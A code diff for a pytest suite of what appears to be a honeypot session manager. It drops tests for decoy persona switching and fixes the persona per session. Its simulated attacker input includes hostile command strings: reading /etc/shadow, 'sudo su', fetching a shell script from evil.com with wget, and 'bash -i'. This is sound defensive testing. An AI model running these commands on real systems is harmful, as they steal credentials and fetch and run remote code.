@@ -302,116 +302,15 @@ class TestUpdateAfterCommand:
         with pytest.raises(KeyError):
             mgr.update_after_command("nonexistent", "ls", "", "fast_path")
 
-    def test_persona_switch_triggered(self, mgr):
-        _create(mgr, session_id="s1")
-        escalation = [
-            "cat /etc/shadow", "sudo su", "wget http://evil.com/shell.sh",
-            "chmod +x shell.sh", "bash -i",
-        ]
-        switch_triggered = False
-        for cmd in escalation:
-            decision = mgr.update_after_command("s1", cmd, "", "fast_path")
-            if decision.trigger_persona_switch:
-                switch_triggered = True
-                break
-        assert switch_triggered
-
 
 # ===================================================================
-# record_persona_switch / complete_transition
+# Persona switching removed in P1
 # ===================================================================
-
-class TestPersonaSwitching:
-
-    def test_record_switch(self, mgr):
-        _create(mgr, session_id="s1")
-        mgr.record_persona_switch("s1", "dev_workstation", transition_steps=4)
-        session = mgr.get_session("s1")
-        assert session.persona_transition_in_progress is True
-        assert session.persona_transition_target == "dev_workstation"
-        assert session.persona_transition_steps_remaining == 4
-        assert session.persona_switch_count == 1
-
-    def test_complete_transition(self, mgr):
-        _create(mgr, session_id="s1")
-        mgr.record_persona_switch("s1", "dev_workstation")
-        mgr.complete_transition("s1")
-        session = mgr.get_session("s1")
-        assert session.active_persona == "dev_workstation"
-        assert session.persona_transition_in_progress is False
-        assert session.persona_transition_target is None
-        assert session.persona_transition_steps_remaining == 0
-
-    def test_switch_preserves_history(self, mgr):
-        _create(mgr, session_id="s1")
-        mgr.update_after_command("s1", "whoami", "ubuntu", "fast_path")
-        mgr.update_after_command("s1", "id", "uid=1000", "fast_path")
-        history_before = len(mgr.get_session("s1").command_history)
-
-        mgr.record_persona_switch("s1", "dev_workstation")
-        mgr.complete_transition("s1")
-
-        assert len(mgr.get_session("s1").command_history) == history_before
-
-    def test_switch_preserves_score(self, mgr):
-        _create(mgr, session_id="s1")
-        mgr.update_after_command("s1", "cat /etc/shadow", "", "fast_path")
-        score_before = mgr.get_session("s1").threat_score
-
-        mgr.record_persona_switch("s1", "dev_workstation")
-        mgr.complete_transition("s1")
-
-        assert mgr.get_session("s1").threat_score == score_before
-
-    def test_switch_preserves_patterns(self, mgr):
-        _create(mgr, session_id="s1")
-        recon = ["whoami", "id", "uname", "hostname", "arch", "w", "who"]
-        for cmd in recon:
-            mgr.update_after_command("s1", cmd, "", "fast_path")
-        patterns_before = set(mgr.get_session("s1").patterns_detected)
-
-        mgr.record_persona_switch("s1", "dev_workstation")
-        mgr.complete_transition("s1")
-
-        assert mgr.get_session("s1").patterns_detected == patterns_before
-
-    def test_switch_preserves_session_id(self, mgr):
-        _create(mgr, session_id="s1")
-        mgr.record_persona_switch("s1", "dev_workstation")
-        mgr.complete_transition("s1")
-        assert mgr.get_session("s1").session_id == "s1"
-
-    def test_double_switch_ignored_during_transition(self, mgr):
-        _create(mgr, session_id="s1")
-        mgr.record_persona_switch("s1", "dev_workstation")
-        mgr.record_persona_switch("s1", "finance_server")
-        session = mgr.get_session("s1")
-        assert session.persona_transition_target == "dev_workstation"
-        assert session.persona_switch_count == 1
-
-    def test_second_switch_after_complete(self, mgr):
-        _create(mgr, session_id="s1")
-        mgr.record_persona_switch("s1", "dev_workstation")
-        mgr.complete_transition("s1")
-        mgr.record_persona_switch("s1", "finance_server")
-        mgr.complete_transition("s1")
-        session = mgr.get_session("s1")
-        assert session.active_persona == "finance_server"
-        assert session.persona_switch_count == 2
-
-    def test_complete_without_switch_is_noop(self, mgr):
-        _create(mgr, session_id="s1")
-        mgr.complete_transition("s1")
-        session = mgr.get_session("s1")
-        assert session.active_persona == "generic_linux"
-
-    def test_unknown_session_raises_on_switch(self, mgr):
-        with pytest.raises(KeyError):
-            mgr.record_persona_switch("nonexistent", "dev_workstation")
-
-    def test_unknown_session_raises_on_complete(self, mgr):
-        with pytest.raises(KeyError):
-            mgr.complete_transition("nonexistent")
+#
+# ``record_persona_switch`` / ``complete_transition`` and the per-session
+# transition fields were removed. The persona is fixed at session creation and
+# never changes. The former ``TestPersonaSwitching`` suite and
+# ``test_persona_switch_triggered`` were deleted (see the P1 removal log).
 
 
 # ===================================================================
@@ -488,13 +387,12 @@ class TestCloseSession:
         assert summary["ip_reputation"]["is_tor"] is True
         assert summary["ip_reputation"]["initial_score_bonus"] == 35
 
-    def test_summary_persona_switch_count(self, mgr):
+    def test_summary_final_persona(self, mgr):
         _create(mgr, session_id="s1")
-        mgr.record_persona_switch("s1", "dev_workstation")
-        mgr.complete_transition("s1")
         summary = mgr.close_session("s1")
-        assert summary["persona_switch_count"] == 1
-        assert summary["final_persona"] == "dev_workstation"
+        # P1: the persona is fixed for the session; it stays what it loaded as.
+        assert summary["final_persona"] == "generic_linux"
+        assert "persona_switch_count" not in summary
 
     def test_double_close_raises(self, mgr):
         _create(mgr, session_id="s1")
@@ -556,14 +454,13 @@ class TestRealisticScenario:
 
         escalate = ["sudo -l", "cat /etc/shadow"]
         for cmd in escalate:
-            d = mgr.update_after_command("attack-1", cmd, "output", "fast_path")
-            if d.trigger_persona_switch:
-                mgr.record_persona_switch("attack-1", d.switch_to_persona)
-                mgr.complete_transition("attack-1")
+            mgr.update_after_command("attack-1", cmd, "output", "fast_path")
 
         session = mgr.get_session("attack-1")
         assert session.threat_score >= score_after_explore
         assert session.total_commands == 10
+        # P1: persona is fixed for the whole session.
+        assert session.active_persona == "generic_linux"
 
         summary = mgr.close_session("attack-1")
         assert summary["total_commands"] == 10
